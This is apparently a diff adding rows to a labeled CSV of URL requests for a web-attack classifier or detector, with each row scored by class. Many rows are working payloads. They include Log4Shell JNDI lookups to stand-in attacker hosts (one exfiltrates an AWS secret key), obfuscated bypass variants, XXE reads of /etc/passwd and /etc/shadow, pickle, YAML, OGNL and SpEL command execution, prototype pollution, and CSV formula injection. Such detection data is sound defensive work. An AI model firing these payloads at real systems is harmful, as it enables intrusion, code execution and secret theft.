+"/api/v1/reports/download.csv?col1=-SUM(1,2)+cmd|' /C calc'!A0",csv_formula_injection,0.65
+"/api/v1/reports/download.csv?col1=@WEBSERVICE(""http://evil.com/ping"")",csv_formula_injection,0.65
+/api/v1/reports/download.csv?sep=;,csv_formula_injection,0.65
 /api/v1/users/1,idor_enumeration,0.65
 /api/v1/users/2,idor_enumeration,0.65
 /api/v1/users/3,idor_enumeration,0.65
@@ -206,15 +1372,179 @@ ${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,0.95
 /cache?key=admin:session,idor_enumeration,0.65
 /api/v1/invoices/1001,idor_enumeration,0.65
 /api/account?user_id=0,idor_enumeration,0.65
+/api/v1/users/0,idor_enumeration,0.65
+/api/v1/users/4,idor_enumeration,0.65
+/api/v1/users/5,idor_enumeration,0.65
+/api/v1/users/100,idor_enumeration,0.65
+/api/v1/users/101,idor_enumeration,0.65
+/api/v1/users/102,idor_enumeration,0.65
+/api/v1/users/103,idor_enumeration,0.65
+/api/v1/users/1/profile,idor_enumeration,0.65
+/api/v1/users/2/settings,idor_enumeration,0.65
+/api/v1/users/3/tokens,idor_enumeration,0.65
+/api/v1/users/4/billing,idor_enumeration,0.65
+/api/v1/invoices/1002,idor_enumeration,0.65
+/api/v1/invoices/1003,idor_enumeration,0.65
+/api/v1/invoices/1004,idor_enumeration,0.65
+/api/v1/invoices/1005/download,idor_enumeration,0.65
+/api/v1/orders/5001,idor_enumeration,0.65
+/api/v1/orders/5002,idor_enumeration,0.65
+/api/v1/orders/5003,idor_enumeration,0.65
+/api/v1/orders/5004/receipt,idor_enumeration,0.65
+/api/v1/documents/201,idor_enumeration,0.65
+/api/v1/documents/202,idor_enumeration,0.65
+/api/v1/documents/203,idor_enumeration,0.65
+/api/v1/tickets/9001,idor_enumeration,0.65
+/api/v1/tickets/9002,idor_enumeration,0.65
+/api/v1/tickets/9003,idor_enumeration,0.65
+/api/v1/messages/701,idor_enumeration,0.65
+/api/v1/messages/702,idor_enumeration,0.65
+/api/v1/messages/703,idor_enumeration,0.65
+/api/account?user_id=1,idor_enumeration,0.65
+/api/account?user_id=2,idor_enumeration,0.65
+/api/account?user_id=3,idor_enumeration,0.65
+/api/profile?uid=10,idor_enumeration,0.65
+/api/profile?uid=11,idor_enumeration,0.65
+/api/profile?uid=12,idor_enumeration,0.65
+/api/download?doc_id=3001,idor_enumeration,0.65
+/api/download?doc_id=3002,idor_enumeration,0.65
+/api/download?doc_id=3003,idor_enumeration,0.65
+/cache?key=user:2,idor_enumeration,0.65
+/cache?key=user:3,idor_enumeration,0.65
+/cache?key=session:1,idor_enumeration,0.65
+/cache?key=session:2,idor_enumeration,0.65
+/cache?key=token:admin,idor_enumeration,0.65
+/api/v2/tenants/1/users,idor_enumeration,0.65
+/api/v2/tenants/2/users,idor_enumeration,0.65
+/api/v2/tenants/3/secrets,idor_enumeration,0.65
+/api/v2/wallets/10001/transactions,idor_enumeration,0.65
+/api/v2/wallets/10002/transactions,idor_enumeration,0.65
+/api/v2/paystubs?employee_id=101,idor_enumeration,0.65
+/api/v2/paystubs?employee_id=102,idor_enumeration,0.65
 /api/bulk?action=deleteAll,api_ws_abuse,0.7
 /api/bulk?action=updateAll,api_ws_abuse,0.7
 /ws?subscribe=admin_events,api_ws_abuse,0.7
 /ws?token=expiredtoken,api_ws_abuse,0.7
 /api/v1/admin/mass-assign?role=superadmin,api_ws_abuse,0.7
 /graphql?mutation=deleteAllUsers,api_ws_abuse,0.7
+/ws?subscribe=internal_logs,api_ws_abuse,0.7
+/ws?subscribe=payment_stream,api_ws_abuse,0.7
+/ws?subscribe=all_tenants,api_ws_abuse,0.7
+/ws?channel=admin.*,api_ws_abuse,0.7
+/ws?channel=private-user-1,api_ws_abuse,0.7
+/ws?channel=system_broadcast&auth=none,api_ws_abuse,0.7
+/ws/v1/stream?topic=audit_events&token=null,api_ws_abuse,0.7
+/socket.io/?EIO=4&transport=websocket&room=admin,api_ws_abuse,0.7
+/socket.io/?EIO=4&transport=polling&sid=hijack_admin,api_ws_abuse,0.7
+/cable/ws?subscribe=AdminNotificationsChannel,api_ws_abuse,0.7
+/hub/signalr/ws?subscribe=admins,api_ws_abuse,0.7
+/api/admin/mass-assign?isAdmin=true,api_ws_abuse,0.7
+/api/admin/mass-assign?role=admin&verified=true,api_ws_abuse,0.7
+/api/admin/mass-assign?role=superadmin&permissions[]=all,api_ws_abuse,0.7
+/api/admin/mass-assign?credit_balance=999999&tier=enterprise,api_ws_abuse,0.7
+/api/admin/mass-assign?organization_id=1&is_owner=true,api_ws_abuse,0.7
+/api/admin/mass-assign?internal_flag=true&bypass_billing=1,api_ws_abuse,0.7
+/api/bulk?action=exportAll,api_ws_abuse,0.7
+/api/bulk?action=purgeAll,api_ws_abuse,0.7
+/api/bulk?action=disableAllMfa,api_ws_abuse,0.7
+"/api/bulk?action=delete&ids=1,2,3,4,5,6,7,8,9,10",api_ws_abuse,0.7
+/api/bulk?action=exportAllCustomers&limit=999999,api_ws_abuse,0.7
+/api/bulk?action=dumpRecords&limit=1000000&offset=0,api_ws_abuse,0.7
+/api/bulk?action=dumpEvents&page_size=500000,api_ws_abuse,0.7
+/graphql?mutation=batchDeleteUsers&count=500,api_ws_abuse,0.7
+/graphql?mutation=aliasBatchQuery&a1=users&a2=users&a3=users,api_ws_abuse,0.7
+/graphql?mutation=promoteUserToAdmin(id:1),api_ws_abuse,0.7
+/graphql?mutation=resetAllPasswords,api_ws_abuse,0.7
+/graphql?mutation=exportDatabase,api_ws_abuse,0.7
+/graphql?mutation=dumpAllUsersWithSecrets,api_ws_abuse,0.7
+/graphql?mutation=readAdminSettings,api_ws_abuse,0.7
+/api/bulk?action=replayAllWebhooks&force=1,api_ws_abuse,0.7
+/api/bulk?action=resetGlobalRateLimit,api_ws_abuse,0.7
+/api/bulk?action=revokeAllTokens&scope=global,api_ws_abuse,0.7
+/api/bulk?action=triggerMaintenanceQueue&force=true,api_ws_abuse,0.7
+/api/admin/impersonate?user_id=1,api_ws_abuse,0.7
+/api/admin/impersonate?target=admin@corp.com,api_ws_abuse,0.7
+/api/admin/tenant-switch?tenant_id=1&override=true,api_ws_abuse,0.7
+/api/admin/feature-flags?enable_all=true&override=1,api_ws_abuse,0.7
+/api/admin/mass-assign?plan=enterprise&price=0,api_ws_abuse,0.7
+/api/admin/mass-assign?coupon=ADMIN100&stack=true,api_ws_abuse,0.7
+/api/admin/mass-assign?transfer_from=1&to=999&amount=50000,api_ws_abuse,0.7
+"/api/admin/mass-assign?scopes=admin:read,admin:write",api_ws_abuse,0.7
+/ws/chat?subscribe=executive-board&bypass=1,api_ws_abuse,0.7
+/ws/events?subscribe=all&replay_from=0,api_ws_abuse,0.7
 ${jndi:ldap://evil.com/a},deserialization_supply_chain,0.95
 /api/login?user=${jndi:rmi://c2.attacker.com/Exploit},deserialization_supply_chain,0.95
 /api/settings?__proto__[admin]=true,deserialization_supply_chain,0.95
 /api/profile?constructor[prototype][isAdmin]=1,deserialization_supply_chain,0.95
 /api/session?data=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==,deserialization_supply_chain,0.95
 "/cart?item=O:8:""stdClass"":1:{s:4:""exec"";s:2:""id"";}",deserialization_supply_chain,0.95
+/search?q=${jndi:ldap://198.51.100.10:1389/Basic/Command/Base64/aWQ=},deserialization_supply_chain,0.95
+/search?q=${jndi:ldaps://c2.evil.tld:636/Exploit},deserialization_supply_chain,0.95
+/search?q=${jndi:dns://leak.attacker.com/${env:AWS_SECRET_ACCESS_KEY}},deserialization_supply_chain,0.95
+/search?q=${jndi:iiop://evil.com:9001/obj},deserialization_supply_chain,0.95
+/search?q=${jndi:nis://evil.com/a},deserialization_supply_chain,0.95
+/search?q=${jndi:nds://evil.com/a},deserialization_supply_chain,0.95
+/search?q=${jndi:corba://evil.com/a},deserialization_supply_chain,0.95
+/login?username=${${lower:j}ndi:${lower:l}dap://evil.com/x},deserialization_supply_chain,0.95
+/login?username=${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://evil.com/x},deserialization_supply_chain,0.95
+/login?username=${jndi:ldap://127.0.0.1#evil.com:1389/a},deserialization_supply_chain,0.95
+/login?username=${${env:BARFOO:-j}ndi${env:BARFOO:-:}${env:BARFOO:-l}dap${env:BARFOO:-:}//evil.com/a},deserialization_supply_chain,0.95
+/api/config?__proto__.isAdmin=true,deserialization_supply_chain,0.95
+/api/config?__proto__[role]=superadmin,deserialization_supply_chain,0.95
+/api/config?__proto__[shell]=/bin/sh,deserialization_supply_chain,0.95
+/api/config?__proto__[argv0]=node,deserialization_supply_chain,0.95
+/api/config?__proto__[NODE_OPTIONS]=--require=/tmp/pwn.js,deserialization_supply_chain,0.95
+/api/config?constructor.prototype.admin=true,deserialization_supply_chain,0.95
+/api/config?constructor[prototype][polluted]=yes,deserialization_supply_chain,0.95
+"/api/merge?payload={""__proto__"":{""admin"":true}}",deserialization_supply_chain,0.95
+"/api/merge?payload={""constructor"":{""prototype"":{""isAdmin"":true}}}",deserialization_supply_chain,0.95
+/api/state?obj=rO0ABXNyAC5qYXZheC5tYW5hZ2VtZW50LkJhZEF0dHJpYnV0ZVZhbHVlRXhwRXhjZXB0aW9u,deserialization_supply_chain,0.95
+/api/state?obj=rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZQ==,deserialization_supply_chain,0.95
+/api/state?obj=aced0005737200116a6176612e7574696c2e486173684d6170,deserialization_supply_chain,0.95
+/api/viewstate?__VIEWSTATE=/wEPDwUKLTEyMzQ1Njc4OQ9kFgJmD2QWAgIDD2QWAgIBDw8WAh4EVGV4dAUHaGFja2VkZGQ=,deserialization_supply_chain,0.95
+/api/pickle?data=gASVIgAAAAAAAACMAm9zlIwGc3lzdGVtlJOUjAJpZJSFlFKULg==,deserialization_supply_chain,0.95
+/api/pickle?data=Y29zCnN5c3RlbQooUydpZCcKdFIu,deserialization_supply_chain,0.95
+"/api/yaml?doc=!!python/object/apply:os.system [""id""]",deserialization_supply_chain,0.95
+"/api/yaml?doc=!!python/object/apply:subprocess.check_output [[""whoami""]]",deserialization_supply_chain,0.95
+"/api/yaml?doc=!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL [""http://evil.com/p.jar""]]]]",deserialization_supply_chain,0.95
+"/cart?item=O:11:""GuzzleHttp\Psr7\FnStream"":1:{s:9:""_fn_close"";s:6:""system"";}",deserialization_supply_chain,0.95
+"/cart?item=a:1:{i:0;O:9:""PageCache"":1:{s:4:""file"";s:15:""/var/www/sh.php"";}}",deserialization_supply_chain,0.95
+"/api/xml?payload=<!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/passwd"">]><root>&xxe;</root>",deserialization_supply_chain,0.95
+"/api/xml?payload=<!DOCTYPE lolz [<!ENTITY lol ""lol""><!ENTITY lol2 ""&lol;&lol;&lol;"">]><x>&lol2;</x>",deserialization_supply_chain,0.95
+"/api/xml?payload=<!DOCTYPE x [<!ENTITY % dtd SYSTEM ""http://evil.com/evil.dtd"">%dtd;]>",deserialization_supply_chain,0.95
+"/api/saml?SAMLResponse=<!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/shadow"">]><samlp:Response/>",deserialization_supply_chain,0.95
+"/api/soap?envelope=<!DOCTYPE test [<!ENTITY xxe SYSTEM ""file:///c:/windows/win.ini"">]><soap:Envelope/>",deserialization_supply_chain,0.95
+/api/package?__proto__[registry]=http://evil.com/npm&pkg=@evil-scope/auth-helper,deserialization_supply_chain,0.95
+/api/npm/install?package=malicious-tarball.tgz&__proto__[scripts][preinstall]=id,deserialization_supply_chain,0.95
+/api/maven/resolve?artifact=com.corp:internal-core:99.0.0&obj=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==,deserialization_supply_chain,0.95
+/api/pip/install?pkg=corp-utils&yaml=!!python/object/apply:os.system,deserialization_supply_chain,0.95
+/api/gradle/plugin?init=${jndi:ldap://attacker.tld/init},deserialization_supply_chain,0.95
+/api/webhook/github?event=workflow_run&payload=${{github.event.issue.title}},deserialization_supply_chain,0.95
+/api/spring/cloud?spring.cloud.function.routing-expression=T(java.lang.Runtime).getRuntime().exec('id'),deserialization_supply_chain,0.95
+/api/ognl?expr=(%23_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS).(@java.lang.Runtime@getRuntime().exec('id')),deserialization_supply_chain,0.95
+/,benign,0.0
+/index,benign,0.0
+/about,benign,0.0
+/pricing,benign,0.0
+/features,benign,0.0
+/faq,benign,0.0
+/help,benign,0.0
+/support,benign,0.0
+/blog,benign,0.0
+/news,benign,0.0
+/catalog,benign,0.0
+/cart,benign,0.0
+/checkout,benign,0.0
+/account,benign,0.0
+/profile,benign,0.0
+/dashboard,benign,0.0
+/settings,benign,0.0
+/notifications,benign,0.0
+/terms,benign,0.0
+/privacy,benign,0.0
+"/graphql?query={users{id,email,passwordHash}}",api_ws_abuse,0.7
+"/graphql?query={allUsers{username,password,apiToken}}",api_ws_abuse,0.7
+"/graphql?query={accounts{owner,secretKey,balance}}",api_ws_abuse,0.7
+"/graphql?query=query{users(limit:10000){id,email,role}}",api_ws_abuse,0.7
+"/graphql?query=mutation{updateUserRole(id:1,role:""ADMIN""){id}}",api_ws_abuse,0.7
+/graphql?query=mutation{deleteAllUsers{count}},api_ws_abuse,0.7
